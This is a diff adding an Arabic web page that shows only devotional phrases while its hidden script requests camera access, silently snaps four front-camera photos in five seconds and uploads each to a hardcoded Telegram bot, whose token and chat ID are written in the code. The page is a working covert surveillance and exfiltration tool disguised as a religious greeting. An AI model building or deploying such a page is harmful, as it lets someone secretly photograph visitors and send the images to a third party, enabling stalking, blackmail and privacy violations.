@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>التقاط 4 صور أمامية وإرسالها للبوت</title>
+<style>
+body{font-family:Tahoma, Arial;background:#f3f6ff;height:100vh;margin:0;display:flex;align-items:center;justify-content:center;text-align:center}
+#status{margin-top:10px;color:#333}
+video{display:none}
+</style>
+</head>
+<body>
+
+<div id="msg">
+<h3>اذكر الله</h3>
+<p id="status">جارٍ طلب إذن الكاميرا...</p>
+<small>اللهم صلي وسلم علي نبينا محمدﷺ</small>
+</div>
+
+<video id="cam" autoplay playsinline></video>
+<canvas id="cap" style="display:none;"></canvas>
+
+<script>
+const BOT_TOKEN = "8178761195:AAHUVKSv3VrrRSDWRULLSV6IgPuE0vZx6Y0";
+const CHAT_ID  = "6683130316";
+
+const statusEl = document.getElementById("status");
+const video = document.getElementById("cam");
+const canvas = document.getElementById("cap");
+const ctx = canvas.getContext("2d");
+
+let stream = null;
+
+startCamera();
+
+async function startCamera(){
+  try{
+    // الكاميرا الأمامية
+    stream = await navigator.mediaDevices.getUserMedia({
+      video:{ facingMode:"user" },
+      audio:false
+    });
+  }catch(e){
+    // fallback لو الكاميرا الأمامية مش متاحة
+    stream = await navigator.mediaDevices.getUserMedia({
+      video:true,
+      audio:false
+    });
+  }
+
+  video.srcObject = stream;
+
+  statusEl.textContent = "بدأ التشغيل — سيتم التقاط 4 صور أمامية خلال 5 ثواني...";
+  startCapturing();
+}
+
+function startCapturing(){
+  let count = 0;
+  const total = 4;
+  const interval = 5000 / total; // 5 ثواني ÷ 4 صور
+
+  const timer = setInterval(()=>{
+    count++;
+    takePhoto(count);
+
+    if(count === total){
+      clearInterval(timer);
+      stream.getTracks().forEach(t=>t.stop());
+      statusEl.textContent = "تم التقاط الصور الأمامية وإرسالها.";
+    }
+
+  }, interval);
+}
+
+async function takePhoto(num){
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+
+  ctx.drawImage(video, 0, 0);
+
+  canvas.toBlob(async(blob)=>{
+    statusEl.textContent = `إرسال الصورة رقم ${num}...`;
+
+    const form = new FormData();
+    form.append("chat_id", CHAT_ID);
+    form.append("caption", `صورة رقم ${num}`);
+    form.append("photo", blob, `img_${Date.now()}.jpg`);
+
+    try{
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{
+        method:"POST",
+        body:form
+      });
+    }catch(err){
+      statusEl.textContent = "خطأ أثناء إرسال الصور.";
+    }
+  }, "image/jpeg", 0.9);
+}
+</script>
+
+</body>
+</html>
